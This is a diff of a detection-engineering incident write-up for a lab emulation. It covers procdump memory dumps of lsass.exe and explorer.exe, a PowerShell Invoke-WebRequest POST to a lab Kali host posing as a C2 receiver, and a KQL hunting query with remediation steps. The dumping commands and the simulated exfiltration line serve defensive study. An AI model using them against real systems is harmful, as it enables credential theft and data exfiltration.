@@ -13,15 +13,16 @@
 ![True Positive](https://img.shields.io/badge/Verdict-True%20Positive-E50000?style=flat-square)
 
 ---
-
 ## ▪️ 1. Executive Summary
 
-This investigation documents a multi-stage attack originating on the endpoint `Azul_Fifty`. The adversary attempted to perform OS Credential Dumping using the Sysinternals `procdump` utility. After an initial failure to dump the `lsass.exe` process, the adversary successfully pivoted to extract the memory of `explorer.exe`. 
+This investigation documents a **controlled multi-stage adversary emulation** executed on the lab endpoint `Azul_Fifty` to validate detection and SOAR automation workflows. Using the Sysinternals `procdump` utility, an initial attempt to dump `lsass.exe` was followed by a pivot to dump the memory of `explorer.exe` to disk.
 
-Following the successful memory dump, the adversary utilized native Windows binaries (Living-Off-The-Land) to exfiltrate the acquired `.dmp` file via an outbound HTTP connection to a known offensive host. The activity represents a complete compromise chain from credential access preparation to data exfiltration.
+Shortly afterwards, a controlled PowerShell HTTP POST request (`Invoke-WebRequest`) was generated toward a local laboratory host (`192.168.1.8:8080`) carrying a benign test payload string to simulate post-dump exfiltration telemetry. Correlating Sysmon Event IDs 1, 11, and 3 alongside `PSReadLine` history demonstrates end-to-end KQL hunting logic and automated Microsoft Sentinel SOAR alerting.
 
-**Verdict:** True Positive.  
-**Action Required:** Immediate network containment of `Azul_Fifty`, credential rotation for the affected user, and escalation to the Incident Response team.
+**Classification:** Controlled Emulation (True Positive Detection Validation).  
+**Production Response (Simulated):** Immediate network containment of `Azul_Fifty`, credential rotation for the affected user, and escalation to Incident Response.
+
+
 > 📖 **Standard Operating Procedure (SOP):** This end-to-end analysis, covering credential dumping telemetry and data exfiltration, follows the detection workflows defined in my [Threat Hunting Playbook: LSASS Access & Credential Dumping](/02-Threat-Hunting-Playbooks/lsass-access/README.md).
 ---
 
@@ -29,9 +30,9 @@ Following the successful memory dump, the adversary utilized native Windows bina
 
 | Tactic | Technique | Description |
 | :--- | :--- | :--- |
-| **Credential Access (TA0006)** | [T1003.001 - OS Credential Dumping: LSASS Memory](https://attack.mitre.org/techniques/T1003/001/) | Attempted memory dump of `lsass.exe` using Procdump. |
-| **Credential Access (TA0006)** | [T1003 - OS Credential Dumping (Secondary Target)](https://attack.mitre.org/techniques/T1003/) | Successful memory dump of `explorer.exe` to bypass LSASS protections. |
-| **Exfiltration (TA0010)** | [T1048 - Exfiltration Over Alternative Protocol](https://attack.mitre.org/techniques/T1048/) | Exfiltration of the dumped file via HTTP POST using PowerShell. |
+| **Credential Access (TA0006)** | [T1003.001 - OS Credential Dumping: LSASS Memory](https://attack.mitre.org/techniques/T1003/001/) | Attempted memory dump of `lsass.exe` using `procdump` *(Emulation Trigger)*. |
+| **Credential Access (TA0006)** | [Process Memory Dumping (Secondary Target)](https://attack.mitre.org/techniques/T1003/) | Successful memory dump of `explorer.exe` documented as suspicious memory access rather than confirmed credential extraction. |
+| **Exfiltration (TA0010)** | [T1048 - Exfiltration Over Alternative Protocol](https://attack.mitre.org/techniques/T1048/) | *Detection Context / Emulation:* Outbound HTTP POST over non-standard port `8080` to a local lab receiver (`192.168.1.8`) simulating egress traffic. |
 
 ---
 
@@ -66,62 +67,64 @@ Following the execution, Sysmon telemetry was analysed to confirm if the memory 
 
 *Note on Telemetry Gaps: Sysmon Event ID 10 (Process Access) was not generated during the dumping of explorer.exe due to standard Sysmon configuration exclusions designed to reduce log fatigue. However, the attack chain was successfully reconstructed by correlating Event IDs 1 and 11.*
 
-
-
-### 🔻 Phase 3: Data Exfiltration
-Forensic analysis of the PowerShell history (via the `PSReadLine` hidden history file) revealed the execution of `Invoke-WebRequest` to send data via HTTP POST to an external Command and Control (C2) server.
+### 🔻 Phase 3: Simulated Data Exfiltration Telemetry
+Forensic review of the PowerShell history (`PSReadLine`) revealed an `Invoke-WebRequest` command sending an HTTP POST request to the laboratory Kali Linux host (`192.168.1.8:8080`):
 
 **PSReadLine Artifact:**
 `Invoke-WebRequest -Uri http://192.168.1.8:8080 -Method Post -Body "Exfiltracion de datos" -UseBasicParsing`
 
-Correlation with Sysmon Event ID 3 confirmed the outgoing connection from the PowerShell process to an external host identified as `kali.broadband`.
+Correlation with Sysmon Event ID 3 confirmed the outbound TCP connection from `powershell.exe` to the private RFC 1918 lab receiver (`kali.broadband`).
 
 **Evidence: Sysmon Event ID 3 (Network Connection)**
-*   **Timestamp:** `2026-09-17 00:15:58.832 (UTC)`
-*   **Source Image:** `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`
-*   **Destination IP / Port:** `192.168.1.8:8080`
-*   **Destination Hostname:** `kali.broadband`
+- **Timestamp:** `2026-09-17 00:15:58.832 (UTC)`
+- **Source Image:** `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`
+- **Destination IP / Port:** `192.168.1.8:8080` *(Internal lab host simulating a C2 receiver)*
+- **Destination Hostname:** `kali.broadband`
+
+*Evidence Scope Note:* The captured `PSReadLine` command transmits a benign test string (`"Exfiltracion de datos"`) to a local lab host rather than transferring `explorer_dump.dmp` to external internet infrastructure. In a production investigation, confirming actual file exfiltration would require payload/proxy inspection or correlating file-read telemetry on the `.dmp` artefact.
+
+
 
 ![Event ID 3](./images/event-3.png)
 > *Figure 3: Sysmon Event ID 3 confirming the outbound network connection to the offensive Kali Linux host over port 8080.*
 
 ---
+## ▪️ 4. Threat Hunting Logic (KQL)
+To proactively surface this sequence in Microsoft Sentinel or Defender, the following proof-of-concept KQL query correlates `procdump` execution targeting high-value processes with subsequent PowerShell outbound web connections within a 15-minute window:
 
-## ▪️4. Threat Hunting Logic (KQL)
-To proactively detect this attack chain in Microsoft Sentinel or Defender, the following Kusto Query Language (KQL) logic correlates the execution of `procdump` with subsequent outbound network connections from PowerShell within a 15-minute window.
-
-```q
-// 1. Detect Procdump execution targeting critical processes (Sysmon Event ID 1)
-let DumpExecution = Sysmon_Event_1_Table
+```k
+// 1. Detect Procdump execution targeting high-value processes (Sysmon Event ID 1)
+let DumpExecution = Sysmon_Event_1_Table // Replace with your SIEM schema (e.g., Event / DeviceProcessEvents)
 | where Image has_any ("procdump.exe", "procdump64.exe")
 | where CommandLine has_any ("lsass.exe", "explorer.exe", "winlogon.exe")
 | project DumpTime = TimeGenerated, Computer, User, DumpProcessId = ProcessId;
 //
 // 2. Correlate with PowerShell outbound connections (Sysmon Event ID 3)
-Sysmon_Event_3_Table
+Sysmon_Event_3_Table // Replace with your SIEM schema (e.g., Event / DeviceNetworkEvents)
 | where Image endswith "powershell.exe"
 | where DestinationPort in (80, 443, 8080)
 | join kind=inner (DumpExecution) on Computer, User
-// 3. Ensure the exfiltration attempt happened shortly after the memory dump
+// 3. Restrict to outbound connections shortly after the memory dump
 | where TimeGenerated between (DumpTime .. (DumpTime + 15m))
 | project AttackTime = TimeGenerated, Computer, User, DumpTime, DestinationIp, DestinationPort
 ```
+> Detection Engineering Note: Joining on Computer and User within a time window identifies behavioural correlation rather than strict causality. In production environments, enrich this rule with Sysmon Event ID 11 (.dmp file creation), ProcessGuid lineage, or proxy/firewall byte-transfer logs to reduce false positives.
 
 ![KQL Detection Results](./images/KQL-2.png)
 > *Figure 4: KQL query execution confirming the correlation between the credential dumping attempt and the subsequent PowerShell exfiltration.*
 
 ---
 
+
 ## ▪️ 5. Conclusion & Response Actions
 
-The detected activity confirms a successful credential dumping and exfiltration operation. The adversary successfully bypassed endpoint defences, dumped the memory of `explorer.exe`, and established an outbound HTTP connection to exfiltrate the payload.
+This controlled emulation validated end-to-end visibility across process creation (Sysmon 1), dump file creation (Sysmon 11), outbound PowerShell telemetry (Sysmon 3), and `PSReadLine` artefacts. While the laboratory POST request carried a benign test string to an internal receiver rather than exfiltrating `explorer_dump.dmp`, the sequence provides a reliable behavioural pattern for KQL hunting and SOAR alerting.
 
-**Recommended Remediation & Detection Tuning:**
+**Recommended Production Remediation & Detection Tuning:**
 
-1.  **Network Controls:** Implement strict egress filtering to block outbound connections on non-standard HTTP ports (e.g., 8080) from standard user endpoints to untrusted internal or external subnets.
-2.  **Endpoint Controls (EDR):** Enhance detection rules to trigger high-severity alerts when `procdump.exe` or `procdump64.exe` are executed targeting critical system processes (including `explorer.exe` and `winlogon.exe`, not just `lsass.exe`).
-3.  **PowerShell Visibility:** Enforce PowerShell Constrained Language Mode to restrict the use of web cmdlets (`Invoke-WebRequest`) by non-administrative accounts, mitigating script-based data exfiltration.
-
+1. **Network Controls:** Implement egress filtering to block outbound connections on non-standard HTTP ports (e.g., `8080`) from standard user endpoints to untrusted subnets.
+2. **Endpoint Controls (EDR):** Trigger high-severity alerts when `procdump.exe` or `procdump64.exe` targets sensitive system processes (`lsass.exe`, `explorer.exe`, `winlogon.exe`).
+3. **PowerShell Visibility:** Enforce PowerShell Constrained Language Mode and Script Block Logging (Event ID `4104`) to restrict and audit web cmdlets (`Invoke-WebRequest`) used by non-administrative accounts.
 ---
 
 ## ▪️ 6. Automated Incident Response (SOAR)
